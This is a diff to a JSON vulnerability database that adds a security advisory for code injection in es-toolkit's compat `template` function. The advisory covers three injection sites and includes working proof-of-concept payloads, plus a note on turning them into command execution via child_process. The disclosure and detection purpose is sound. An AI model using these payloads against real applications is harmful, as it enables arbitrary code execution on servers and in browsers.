use the fetch adapter and pass a real AbortSignal, running alongside a dependency able to inject a function value into Object.prototype. Whether this leads to remote code execution depends on the runtime and process environment. Default deployments (http/xhr adapter, no pollution primitive) are not reachable through this defect alone.\n</details>",
+          "info": [
+            "https://github.com/axios/axios/security/advisories/GHSA-6746-99mh-37fc",
+            "https://github.com/axios/axios/pull/11242",
+            "https://github.com/axios/axios/commit/2498c233438eb72c9a9ee8540ded19c6ef4224fa",
+            "https://github.com/axios/axios/blob/v1.20.0/lib/helpers/composeSignals.js#L36-L46",
+            "https://github.com/axios/axios/releases/tag/v1.21.0",
+            "https://www.vulncheck.com/advisories/axios-1.7.6-before-1.21.0-denial-of-service-via-prototype-polluted-unsubscribe"
           ]
         }
       ],
@@ -18577,7 +18601,34 @@
       }
     },
     "es-toolkit": {
-      "vulnerabilities": [],
+      "vulnerabilities": [
+        {
+          "atOrAbove": "1.26.0",
+          "below": "1.53.1",
+          "severity": "high",
+          "cwe": [
+            "CWE-1336",
+            "CWE-94",
+            "CWE-95"
+          ],
+          "identifiers": {
+            "summary": "es-toolkit `compat` `template` compiles attacker-controlled options into executable source (three injection sites)",
+            "githubID": "GHSA-mc5p-3gj7-h877",
+            "CVE": [
+              "CVE-2026-144776"
+            ]
+          },
+          "details": "### Summary\n\n`template` in `es-toolkit/compat` assembles the body of a JavaScript function as\na string and compiles it with `new Function`. Three separate values taken from\nthe caller's `options` object are spliced into that source with no validation:\n\n1. **`options.variable`** — spliced into the generated function's parameter list\n2. **the keys of `options.imports`** — passed to `new Function` as parameter names\n3. **`options.sourceURL`** — placed in a `//# sourceURL=` line comment, with only\n   `\\r` and `\\n` stripped\n\nAn application that lets untrusted input reach any one of these options gives the\nattacker arbitrary JavaScript execution. In every case the injected code runs at\n**compile time**, during the `template(...)` call itself, before the returned\ntemplate function is ever invoked with data.\n\nThe three sites are reported together because they share one sink\n(`src/compat/string/template.ts:187`) and one fix strategy: validate or\nneutralise every option-derived value before it reaches source position.\n\nlodash tracks these separately: site 1 is **CVE-2021-23337**\n([GHSA-35jh-r3h4-6jhm](https://github.com/advisories/GHSA-35jh-r3h4-6jhm),\nCVSS 7.2), site 2 is **CVE-2026-4800**\n([GHSA-r5fr-rjxr-66jc](https://github.com/advisories/GHSA-r5fr-rjxr-66jc),\nCVSS 8.1), and site 3 has no CVE because lodash hardened it proactively in\n4.17.21. **None of the three is fixed in es-toolkit as of 1.51.0.**  Fixed in 1.53.1.\n\n### Details\n\nAll three sites feed a single `new Function` call:\n\n```ts\n// src/compat/string/template.ts:187\nconst result = attempt(() => new Function(...importsKeys, `${sourceURL}return ${compiledFunction}`)(...importValues));\n```\n\nNote that the constructed function is invoked immediately, which is what turns\neach injection into execution rather than a latent payload.\n\n#### Site 1 — `options.variable`\n\n```ts\n// src/compat/string/template.ts:179-185\nconst compiledFunction = `function(${options.variable || 'obj'}) {\n  let __p = '';\n  ${options.variable ? '' : 'if (obj == null) { obj = {}; }'}\n\n  ${options.variable ? source : `with(obj) {\\n${source}\\n}`}\n  return __p;\n}`;\n```\n\n`options.variable` is interpolated verbatim into the parameter position. A value\nof `){ /* code */ }; with(obj` closes the parameter list, opens a body holding\nattacker code, and re-opens a `with(obj` block so the rest of the generated\nsource still parses.\n\nlodash 4.17.21 fixed this by rejecting `variable` values that are not plain\nidentifiers.\n\n#### Site 2 — keys of `options.imports`\n\n```ts\n// src/compat/string/template.ts:172-173\nconst importsKeys = Object.keys(imports);\nconst importValues = Object.values(imports);\n```\n\n`new Function(...)` parses its leading arguments as a parameter list, so each key\nlands in source position. JavaScript allows default-value expressions in a\nparameter list, so a key such as `x = (/* code */)` is parsed as a parameter with\na default, and that expression is evaluated when the function is called — which\n`template` does immediately.\n\nThis site is easy to miss when hardening, because the *values* of `imports` are\nthe obvious attack surface and are handled safely; it is the *keys* that reach\nsource position. No identifier validation is applied to `importsKeys` anywhere.\n\n#### Site 3 — `options.sourceURL`\n\n```ts\n// src/compat/string/template.ts:175-177\nconst sourceURL = `//# sourceURL=${\n  options.sourceURL ? String(options.sourceURL).replace(/[\\r\\n]/g, ' ') : `es-toolkit.templateSource[${Date.now()}]`\n}\\n`;\n```\n\nThe character class `[\\r\\n]` covers only CR and LF. Per ECMA-262 the\nLineTerminator production also includes **U+2028 LINE SEPARATOR** and **U+2029\nPARAGRAPH SEPARATOR**, and a `SingleLineComment` runs to the next\nLineTerminator — so either character terminates the `//# sourceURL=` comment and\nreturns the parser to source position.\n\nlodash fixed the same sink in 4.17.21 by normalising *all* whitespace, and its\nsource comment states the reasoning directly:\n\n```js\n// lodash 4.17.21, lodash.js:14868-14874\n// Use a sourceURL for easier debugging.\n// The sourceURL gets injected into the source that's eval-ed, so be careful\n// to normalize all kinds of whitespace, so e.g. newlines (and unicode versions of it) can't sneak in\n// and escape the comment, thus injecting code that gets evaled.\nvar sourceURL = '//# sourceURL=' +\n  (hasOwnProperty.call(options, 'sourceURL')\n    ? (options.sourceURL + '').replace(/\\s/g, ' ')\n    : ...\n```\n\nJavaScript's `\\s` class matches U+2028 and U+2029, so changing\n`replace(/[\\r\\n]/g, ' ')` to `replace(/\\s/g, ' ')` brings es-toolkit in line with\nlodash and closes this site.\n\n### PoC\n\n```sh\nnpm install es-toolkit@1.51.0\n```\n\nEach snippet is independent; run in a fresh process.\n\n```js\n// Site 1 - options.variable\nconst { template } = require('es-toolkit/compat');\ntemplate('', { variable: '){ globalThis.PWNED = process.pid }; with(obj' })();\nconsole.log('executed:', globalThis.PWNED !== undefined, '| pid:', globalThis.PWNED);\n// es-toolkit 1.51.0: executed: true | pid: 47743\n```\n\n```js\n// Site 2 - keys of options.imports\nconst { template } = require('es-toolkit/compat');\ntemplate('', { imports: { 'x = (globalThis.PWNED = process.pid)': undefined } })();\nconsole.log('executed:', globalThis.PWNED !== undefined, '| pid:', globalThis.PWNED);\n// es-toolkit 1.51.0: executed: true | pid: 47744\n```\n\n```js\n// Site 3 - options.sourceURL, escaping the comment with U+2029\nconst { template } = require('es-toolkit/compat');\ntemplate('hi', { sourceURL: 'a.js\\u2029globalThis.PWNED = process.pid\\u2029//' })();\nconsole.log('executed:', globalThis.PWNED !== undefined, '| pid:', globalThis.PWNED);\n// es-toolkit 1.51.0: executed: true | pid: 47745\n```\n\nU+2028 works identically at site 3:\n\n```js\nconst { template } = require('es-toolkit/compat');\ntemplate('hi', { sourceURL: 'a.js\\u2028globalThis.PWNED_2028 = 1\\u2028//' })();\nconsole.log(globalThis.PWNED_2028); // 1\n```\n\nNegative control for site 3 — the two characters that *are* stripped:\n\n```js\nconst { template } = require('es-toolkit/compat');\ntemplate('hi', { sourceURL: 'a.js\\nglobalThis.PWNED_NL = 1\\n//' })();\nconsole.log(globalThis.PWNED_NL); // undefined  (\\n is replaced with a space)\n```\n\nSite 3's payloads use `\\u2028` / `\\u2029` escape sequences inside ordinary\nJavaScript string literals, so every snippet above is copy-pasteable as plain\nASCII.\n\nAll five snippets verified on 1.51.0. Note that sites 1 and 2 fire even though\nthe template string is empty and the compiled template is called with no data.\nReplacing any payload with `require('child_process').execSync('id')` gives\ncommand execution in a Node process.\n\n### Impact\n\nCode injection / arbitrary code execution in the JavaScript context that\ncompiles the template. In Node.js this is full remote code execution on the\nserver — the injected code has access to `require`, `process` and the\nfilesystem. In a browser bundle it is script execution in the page's origin.\n\nAn application is affected whenever any part of the `options` object handed to\n`template` derives from untrusted input. Realistic paths to each site:\n\n- **`variable`** and **`imports`** — a templating or theming feature where a\n  stored template record carries its own render options, or an API that accepts\n  template settings alongside a template body.\n- **`sourceURL`** — the broadest exposure of the three, because `sourceURL` is a\n  *debugging* option whose value is naturally derived from a template's name,\n  path or record id. Code that renders user-uploaded or database-stored\n  templates and sets `sourceURL` to the template's filename for stack-trace\n  readability is directly exploitable by anyone who can control that name.\n\nBecause the code runs at compile time, merely *preparing* a template is enough;\nan application that compiles templates ahead of use, or that compiles and\ndiscards on a validation path, is still exploitable.\n\nOnly `es-toolkit/compat` is affected; the modern root entry (`es-toolkit`) does\nnot export `template`.",
+          "info": [
+            "https://github.com/toss/es-toolkit/security/advisories/GHSA-mc5p-3gj7-h877",
+            "https://github.com/toss/es-toolkit/commit/7204b9b47cfb07e1ada0b0aa6d089660d1b51693",
+            "https://github.com/toss/es-toolkit/releases/tag/v1.53.1",
+            "https://vuldb.com/cve/CVE-2026-144776",
+            "https://vuldb.com/submit/1083877",
+            "https://vuldb.com/vuln/449626"
+          ]
+        }
+      ],
       "extractors": {
         "filename": [
           "es-toolkit-(§§version§§)(?:\\.min)?\\.js"
